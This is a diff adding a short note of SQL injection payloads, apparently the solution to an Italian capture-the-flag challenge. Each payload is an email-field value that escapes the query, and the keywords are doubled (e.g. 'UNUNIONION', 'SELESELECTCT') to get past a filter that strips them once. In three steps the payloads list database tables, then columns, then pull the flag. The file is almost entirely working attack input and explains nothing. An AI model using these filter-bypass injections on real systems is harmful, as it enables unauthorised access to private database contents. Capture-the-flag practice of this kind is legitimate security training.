@@ -1,0 +1,10 @@
+
+email= ' UNUNIONION SELESELECTCT table_name FROFROMM information_schema.tables LIMILIMITT 1 OFFOFFSETSET 1 -- 
+
+
+email= ' UNUNIONION SELESELECTCT column_name FROFROMM information_schema.columns WHERWHEREE table_name = 'qua_trovi_la_tua_fflaglag' -- 
+
+
+per la soluzione:
+
+email= ' UNUNIONION SELESELECTCT la_flflagag_sta_qua FROFROMM qua_trovi_la_tua_flaflagg -- -
